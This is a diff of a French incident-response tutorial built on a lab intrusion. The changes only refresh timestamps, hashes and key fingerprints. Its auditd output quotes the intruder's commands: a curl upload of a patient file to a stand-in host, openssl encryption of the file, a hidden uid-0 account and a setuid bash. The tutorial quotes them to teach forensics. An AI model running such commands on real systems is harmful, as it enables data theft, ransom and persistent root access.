@@ -63,10 +63,10 @@ R-TILLEULS#configure terminal
 Enter configuration commands, one per line.  End with CNTL/Z.
 R-TILLEULS(config)#interface GigabitEthernet0/2
 R-TILLEULS(config-if)#shutdown
-*Dec 23 17:27:33.031: %LINK-5-CHANGED: Interface GigabitEthernet0/2, changed state to administratively down
-*Dec 23 17:27:33.031: %LINEPROTO-5-UPDOWN: Line protocol on Interface GigabitEthernet0/2, changed state to down
+*Dec 23 17:27:40.932: %LINK-5-CHANGED: Interface GigabitEthernet0/2, changed state to administratively down
+*Dec 23 17:27:40.932: %LINEPROTO-5-UPDOWN: Line protocol on Interface GigabitEthernet0/2, changed state to down
 R-TILLEULS(config-if)#end
-*Dec 23 17:27:33.031: %SYS-5-CONFIG_I: Configured from console by console
+*Dec 23 17:27:40.932: %SYS-5-CONFIG_I: Configured from console by console
 R-TILLEULS#show ip interface brief | include 0/2
 GigabitEthernet0/2         203.0.113.1     YES manual administratively down down
 ```
@@ -97,7 +97,7 @@ root@srv-tilleuls:~/incident# cp -a /var/log /srv/dossiers /etc/passwd /etc/cron
 root@srv-tilleuls:~/incident# cd
 root@srv-tilleuls:~# tar czf incident.tgz incident
 root@srv-tilleuls:~# sha256sum incident.tgz
-879d5bf5ae49a12dcc784dfc8e14e03af0618c2350154d22011df9a295a1e2a8  incident.tgz
+491f15add6105cc7302e0281d477206c338238b86548e86ad27aa2be78446dde  incident.tgz
 ```
 
 La date, qui est connecté, les connexions, les processus, puis une copie complète des journaux et des fichiers suspects. L'option `-a` de `cp` conserve les dates et les propriétaires : sans elle, toutes les traces auraient l'heure de *votre* passage. L'empreinte, enfin, prouvera plus tard que l'archive n'a pas changé : recopiez-la sur la feuille de papier.
@@ -107,7 +107,7 @@ Et une preuve ne reste pas chez la victime. Par chance, nous avons une fente, au
 ```console
 root@srv-tilleuls:~# ssh -i /root/.ssh/sauvegarde depot@192.168.20.20 < incident.tgz
 Pseudo-terminal will not be allocated because stdin is not a terminal.
-recu : 2026-12-23_17-27-33.9O4Ich.tar, 1198297 octets
+recu : 2026-12-23_17-27-41.iKVC8i.tar, 1197752 octets
 ```
 
 La sauvegarde automatique vient de servir de coffre à scellés.
@@ -130,13 +130,13 @@ Mais il existe une copie, dans un endroit que l'intrus ne pouvait pas atteindre 
 ```console
 root@srv-sauvegarde:~/restauration# cd /var/log/distant/srv-tilleuls
 root@srv-sauvegarde:/var/log/distant/srv-tilleuls# grep "(to " su.log
-Dec 23 17:27:27 srv-tilleuls su[1831]: (to camille) julien on pts/2
+Dec 23 17:27:35 srv-tilleuls su[1831]: (to camille) julien on pts/2
 root@srv-sauvegarde:/var/log/distant/srv-tilleuls# grep COMMAND sudo.log | tail -n 1
-Dec 23 17:27:27 srv-tilleuls sudo:  camille : PWD=/home/camille ; USER=root ; COMMAND=/usr/bin/bash /var/tmp/.maj.sh
+Dec 23 17:27:35 srv-tilleuls sudo:  camille : PWD=/home/camille ; USER=root ; COMMAND=/usr/bin/bash /var/tmp/.maj.sh
 root@srv-sauvegarde:/var/log/distant/srv-tilleuls# grep Accepted sshd.log | tail -n 3
-Dec 23 17:06:27 srv-tilleuls sshd[1649]: Accepted publickey for julien from 192.168.10.20 port 49159 ssh2: ED25519 SHA256:5Df2/lO1Y8K+Vh9q3VtQRHAT3Ghaxn4Pnij1bDNWOnU
-Dec 23 17:07:27 srv-tilleuls sshd[1732]: Accepted publickey for julien from 192.168.10.20 port 49160 ssh2: ED25519 SHA256:5Df2/lO1Y8K+Vh9q3VtQRHAT3Ghaxn4Pnij1bDNWOnU
-Dec 23 17:27:27 srv-tilleuls sshd[1784]: Accepted publickey for julien from 192.168.10.20 port 49161 ssh2: ED25519 SHA256:5Df2/lO1Y8K+Vh9q3VtQRHAT3Ghaxn4Pnij1bDNWOnU
+Dec 23 17:06:35 srv-tilleuls sshd[1649]: Accepted publickey for julien from 192.168.10.20 port 49159 ssh2: ED25519 SHA256:Q0qPBRq9MblLvR3wH/K9VvxIBEGXxTTW4R8XT6FxCa0
+Dec 23 17:07:35 srv-tilleuls sshd[1732]: Accepted publickey for julien from 192.168.10.20 port 49160 ssh2: ED25519 SHA256:Q0qPBRq9MblLvR3wH/K9VvxIBEGXxTTW4R8XT6FxCa0
+Dec 23 17:27:35 srv-tilleuls sshd[1784]: Accepted publickey for julien from 192.168.10.20 port 49161 ssh2: ED25519 SHA256:Q0qPBRq9MblLvR3wH/K9VvxIBEGXxTTW4R8XT6FxCa0
 root@srv-sauvegarde:/var/log/distant/srv-tilleuls# cd
 ```
 
@@ -154,7 +154,7 @@ Regardez la ligne suivante du même journal :
 
 ```console
 root@srv-sauvegarde:~# grep "session opened for user root" /var/log/distant/srv-tilleuls/sudo.log | tail -n 1
-Dec 23 17:27:27 srv-tilleuls sudo: pam_unix(sudo:session): session opened for user root(uid=0) by julien(uid=1000)
+Dec 23 17:27:35 srv-tilleuls sudo: pam_unix(sudo:session): session opened for user root(uid=0) by julien(uid=1000)
 ```
 
 `by julien(uid=1000)`. Le numéro est celui de Camille, mais le nom est celui de la personne connectée au terminal. Et nous avons mieux : la boîte noire. L'intrus l'a arrêtée, mais **après** l'avoir laissée enregistrer tout ce qui précédait. Il a aussi voulu effacer ses règles ; notre verrou `-e 2` a refusé. L'option `-ul` de `ausearch` cherche par `auid`, le bracelet posé à l'entrée, celui qui ne change jamais :
@@ -165,7 +165,7 @@ proctitle=su - camille -c sudo -S bash /var/tmp/.maj.sh
 proctitle=sudo bash /var/tmp/.maj.sh
 proctitle=bash /var/tmp/.maj.sh
 proctitle=curl -s -m 5 -T /srv/dossiers/patients.csv http://203.0.113.66:8080/
-proctitle=openssl enc -aes-256-cbc -pbkdf2 -k 8692211337092 -in /srv/dossiers/patients.csv -out /srv/dossiers/patients.csv.verrouille
+proctitle=openssl enc -aes-256-cbc -pbkdf2 -k 104022974615526 -in /srv/dossiers/patients.csv -out /srv/dossiers/patients.csv.verrouille
 proctitle=rm /srv/dossiers/patients.csv
 proctitle=useradd -o -u 0 -g 0 -M -d /root -s /bin/bash -c maintenance support
 proctitle=install -m 4755 /bin/bash /usr/local/bin/.maj
@@ -332,10 +332,10 @@ Le chemin est celui du chapitre 28. Un seul piège : quelle archive choisir ? Pa
 
 ```console
 root@srv-sauvegarde:~# ls -l /srv/depots
-total 3088
--rw------- 1 depot depot  977106 Dec 23 16:05 2026-12-23_16-05-26.JoqfxP.tar
--rw------- 1 depot depot  979745 Dec 23 16:06 2026-12-23_16-06-27.0aOfMB.tar
--rw------- 1 depot depot 1198297 Dec 23 17:27 2026-12-23_17-27-33.9O4Ich.tar
+total 3092
+-rw------- 1 depot depot  982464 Dec 23 16:05 2026-12-23_16-05-34.GQdkgz.tar
+-rw------- 1 depot depot  979307 Dec 23 16:06 2026-12-23_16-06-35.MaN9xu.tar
+-rw------- 1 depot depot 1197752 Dec 23 17:27 2026-12-23_17-27-41.iKVC8i.tar
 root@srv-sauvegarde:~# mkdir -m 700 /root/restauration
 root@srv-sauvegarde:~# cd /root/restauration
 root@srv-sauvegarde:~/restauration# tar xf "$(ls /srv/depots/*.tar | tail -n 2 | head -n 1)"
@@ -385,11 +385,11 @@ Une curiosité, avant de rouvrir. Relisez la ligne `openssl enc` de la boîte no
 
 ```console
 root@srv-tilleuls:~# ausearch -k racine -ul julien -i | grep -oE 'enc .* -k [0-9]+' | grep -oE '[0-9]+$'
-8692211337092
+104022974615526
 ```
 
 ```console
-root@srv-tilleuls:~# openssl enc -d -aes-256-cbc -pbkdf2 -k 8692211337092 -in /root/incident/dossiers/patients.csv.verrouille | head -n 2
+root@srv-tilleuls:~# openssl enc -d -aes-256-cbc -pbkdf2 -k 104022974615526 -in /root/incident/dossiers/patients.csv.verrouille | head -n 2
 id;animal;espece;proprietaire;telephone;dernier_soin
 1;Moka;chat;Louise Bernard;06 12 34 56 78;vaccin rage
 ```
@@ -420,10 +420,10 @@ R-TILLEULS#configure terminal
 Enter configuration commands, one per line.  End with CNTL/Z.
 R-TILLEULS(config)#interface GigabitEthernet0/2
 R-TILLEULS(config-if)#no shutdown
-*Dec 23 17:27:38.532: %LINK-3-UPDOWN: Interface GigabitEthernet0/2, changed state to up
-*Dec 23 17:27:38.532: %LINEPROTO-5-UPDOWN: Line protocol on Interface GigabitEthernet0/2, changed state to up
+*Dec 23 17:27:46.482: %LINK-3-UPDOWN: Interface GigabitEthernet0/2, changed state to up
+*Dec 23 17:27:46.482: %LINEPROTO-5-UPDOWN: Line protocol on Interface GigabitEthernet0/2, changed state to up
 R-TILLEULS(config-if)#end
-*Dec 23 17:27:38.532: %SYS-5-CONFIG_I: Configured from console by console
+*Dec 23 17:27:46.482: %SYS-5-CONFIG_I: Configured from console by console
 R-TILLEULS#show ip interface brief | include 0/2
 GigabitEthernet0/2         203.0.113.1     YES manual up                    up
 ```
@@ -435,7 +435,7 @@ root@pc-pirate:~# curl -sk https://192.168.20.10
 
 ```console
 root@srv-tilleuls:~# sauvegarde
-recu : 2026-12-23_17-27-39.cCoWy9.tar, 983605 octets
+recu : 2026-12-23_17-27-47.ztD0RN.tar, 979591 octets
 root@srv-tilleuls:~# rapport-securite | head -n 4
 Rapport de srv-tilleuls, le 23/12/2026 a 17:27
 --- Connexions SSH acceptees
